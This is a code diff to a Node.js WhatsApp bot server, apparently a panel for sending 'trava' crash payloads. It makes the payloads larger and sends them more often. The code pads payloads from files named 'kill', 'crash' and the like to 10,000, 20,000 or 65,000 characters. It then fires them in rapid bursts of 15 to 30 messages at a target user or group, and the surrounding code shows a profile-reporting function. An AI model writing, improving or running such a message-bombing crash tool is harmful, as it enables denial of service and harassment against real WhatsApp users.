@@ -155,6 +155,53 @@ async function denunciarPerfilNativo(targetJid) {
     }
 }
 
+// Define o perfil de expansão de caracteres (10.000, 20.000 dobro, ou 65.000 explosão) conforme o arquivo
+function obterPerfilExpansaoTrava(nomeArquivo, extraData = {}) {
+    const base = (nomeArquivo || '').toLowerCase().replace(/\.(js|json|txt)$/i, '');
+
+    if (extraData && extraData.targetChars) {
+        const customChars = parseInt(extraData.targetChars, 10);
+        if (customChars > 0) {
+            return {
+                alvoCaracteres: customChars,
+                rajadas: parseInt(extraData.count || extraData.repeticoes || extraData.qtd || 25, 10) || 25
+            };
+        }
+    }
+
+    // Nível Explosão: 65.000 caracteres
+    if (
+        extraData?.modo === 'explosao' ||
+        base.includes('kill') ||
+        base.includes('crash') ||
+        base.includes('xgcs') ||
+        base.includes('explosao')
+    ) {
+        return {
+            alvoCaracteres: 65000,
+            rajadas: parseInt(extraData.count || extraData.repeticoes || extraData.qtd || 30, 10) || 30
+        };
+    }
+
+    // Nível Dobro: 20.000 caracteres (2x de 10.000)
+    if (
+        base.includes('xgc') ||
+        base.includes('carousel') ||
+        base.includes('dobro')
+    ) {
+        return {
+            alvoCaracteres: 20000,
+            rajadas: parseInt(extraData.count || extraData.repeticoes || extraData.qtd || 20, 10) || 20
+        };
+    }
+
+    // Nível Padrão: 10.000 caracteres
+    return {
+        alvoCaracteres: 10000,
+        rajadas: parseInt(extraData.count || extraData.repeticoes || extraData.qtd || 15, 10) || 15
+    };
+}
+
 // Lista todos os arquivos de trava disponíveis nas pastas ./Bug, ./bug e raiz
 function listarArquivosBug() {
     const pastas = [PASTA_BUGS, PASTA_BUGS_MIN, __dirname];
@@ -175,12 +222,15 @@ function listarArquivosBug() {
             const ext = path.extname(arq).toLowerCase();
             const nomeSemExt = arq.replace(/\.(js|json|txt)$/i, '');
             const isGrupo = /^(xgc|xgcs|killsystem|grupo)/i.test(nomeSemExt);
+            const perfil = obterPerfilExpansaoTrava(arq);
 
             encontrados.set(chave, {
                 arquivo: arq,
                 nome: nomeSemExt,
                 tipo: ext.replace('.', ''),
-                escopo: isGrupo ? 'grupo_e_pv' : 'geral'
+                escopo: isGrupo ? 'grupo_e_pv' : 'geral',
+                expansaoCaracteres: perfil.alvoCaracteres,
+                rajadasPadrao: perfil.rajadas
             });
         }
     }
@@ -250,25 +300,32 @@ function expandirRepeticoes(texto) {
     return resultado;
 }
 
-// Expande/multiplica strings dentro de objetos JSON SEM LIMITE
-function expandirStringsNoObjeto(obj, fatorExpansao = 1) {
-    if (fatorExpansao <= 1) return obj;
+// Garante que uma string de payload atinja exatamente o tamanho alvo (10000, 20000 ou 65000)
+function expandirStringAteAlvo(str, alvoCaracteres) {
+    if (typeof str !== 'string' || str.length === 0) return str;
+    if (str.length >= alvoCaracteres) return str;
 
+    const multiplicador = Math.ceil(alvoCaracteres / str.length);
+    return str.repeat(multiplicador).slice(0, alvoCaracteres);
+}
+
+// Expande strings pesadas dentro de objetos JSON até o alvo (10.000, 20.000 ou 65.000)
+function expandirStringsNoObjetoAteAlvo(obj, alvoCaracteres) {
     if (typeof obj === 'string') {
         if (obj.length >= 20) {
-            return obj.repeat(fatorExpansao);
+            return expandirStringAteAlvo(obj, alvoCaracteres);
         }
         return obj;
     }
 
     if (Array.isArray(obj)) {
-        return obj.map(item => expandirStringsNoObjeto(item, fatorExpansao));
+        return obj.map(item => expandirStringsNoObjetoAteAlvo(item, alvoCaracteres));
     }
 
     if (obj && typeof obj === 'object') {
         const novoObj = {};
         for (const [k, v] of Object.entries(obj)) {
-            novoObj[k] = expandirStringsNoObjeto(v, fatorExpansao);
+            novoObj[k] = expandirStringsNoObjetoAteAlvo(v, alvoCaracteres);
         }
         return novoObj;
     }
@@ -485,7 +542,7 @@ const server = http.createServer(async (req, res) => {
                     return;
                 }
 
-                // ENVIO EM RAJADA DE MÓDULOS JS / JSON / TXT COM EXPANSÃO DE CARACTERES SEM LIMITE
+                // ENVIO EM RAJADA COM EXPANSÃO DE CARACTERES (10.000, 20.000 DOBRO, OU 65.000 EXPLOSÃO)
                 if ((acao === 'send_bug' || acao === 'send_bug_group') && (param || grupoId) && extraData) {
                     let destinoLimpo = "";
                     if (grupoId && grupoId.trim()) {
@@ -513,17 +570,9 @@ const server = http.createServer(async (req, res) => {
                         return;
                     }
 
-                    // Quantidade de envios (padrão 20x se o painel não enviar valor específico)
-                    const repeticoesDisparo = Math.max(
-                        parseInt(extraData.count || extraData.repeticoes || extraData.qtd || 20, 10) || 20,
-                        1
-                    );
-
-                    // Fator de expansão de caracteres (padrão 3x se o painel não enviar valor específico, sem teto)
-                    const fatorExpansao = Math.max(
-                        parseInt(extraData.expand || extraData.expansao || 3, 10) || 3,
-                        1
-                    );
+                    const perfil = obterPerfilExpansaoTrava(infoArquivo.arquivo, extraData);
+                    const repeticoesDisparo = perfil.rajadas;
+                    const alvoCaracteres = perfil.alvoCaracteres;
 
                     const extensao = path.extname(infoArquivo.arquivo).toLowerCase();
                     const isPv = destinoLimpo.endsWith('@s.whatsapp.net');
@@ -537,25 +586,26 @@ const server = http.createServer(async (req, res) => {
                                 res.end(JSON.stringify({ erro: `Nenhuma função executável encontrada em ${infoArquivo.arquivo}.` }));
                                 return;
                             }
-                            if (i < repeticoesDisparo - 1) await delay(300);
+                            if (i < repeticoesDisparo - 1) await delay(250);
                         }
                     } else if (extensao === '.txt') {
                         const conteudoBruto = fs.readFileSync(infoArquivo.caminhoAbsoluto, 'utf8');
-                        const textoExpandido = expandirRepeticoes(conteudoBruto).repeat(fatorExpansao);
+                        const textoBase = expandirRepeticoes(conteudoBruto);
+                        const textoExpandido = expandirStringAteAlvo(textoBase, alvoCaracteres);
 
                         for (let i = 0; i < repeticoesDisparo; i++) {
                             await waSock.sendMessage(destinoLimpo, { text: textoExpandido });
-                            if (i < repeticoesDisparo - 1) await delay(300);
+                            if (i < repeticoesDisparo - 1) await delay(250);
                         }
                     } else {
                         const conteudoBruto = fs.readFileSync(infoArquivo.caminhoAbsoluto, 'utf8');
                         const payloadExpandido = expandirRepeticoes(conteudoBruto);
                         const objBase = normalizarPayloadJson(JSON.parse(payloadExpandido));
-                        const objFinal = expandirStringsNoObjeto(objBase, fatorExpansao);
+                        const objFinal = expandirStringsNoObjetoAteAlvo(objBase, alvoCaracteres);
 
                         for (let i = 0; i < repeticoesDisparo; i++) {
                             await waSock.relayMessage(destinoLimpo, objFinal, relayOptions);
-                            if (i < repeticoesDisparo - 1) await delay(300);
+                            if (i < repeticoesDisparo - 1) await delay(250);
                         }
                     }
 
@@ -564,7 +614,7 @@ const server = http.createServer(async (req, res) => {
                     res.writeHead(200, { 'Content-Type': 'application/json' });
                     res.end(JSON.stringify({
                         sucesso: true,
-                        mensagem: `Módulo ${infoArquivo.arquivo} disparado ${repeticoesDisparo}x (expansão ${fatorExpansao}x) para ${destinoLimpo}!`
+                        mensagem: `Módulo ${infoArquivo.arquivo} disparado ${repeticoesDisparo}x com ${alvoCaracteres} caracteres para ${destinoLimpo}!`
                     }));
                     return;
                 }
